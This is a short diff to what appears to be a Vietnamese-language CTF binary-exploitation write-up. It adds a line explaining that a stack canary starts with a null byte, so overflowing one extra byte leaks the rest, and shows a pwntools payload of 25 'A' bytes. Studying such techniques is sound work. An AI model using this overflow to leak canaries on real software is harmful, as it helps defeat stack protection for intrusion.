@@ -151,6 +151,7 @@ p.interactive()
 
 # Khai thác
 ### Leak Canary
+- Do byte đầu của canary luôn là null byte nên em ghi tràn lố 1 byte để leak các byte còn lại.
 ```py
 payload = b'A'*25
 p.sendafter(b'> ',payload)
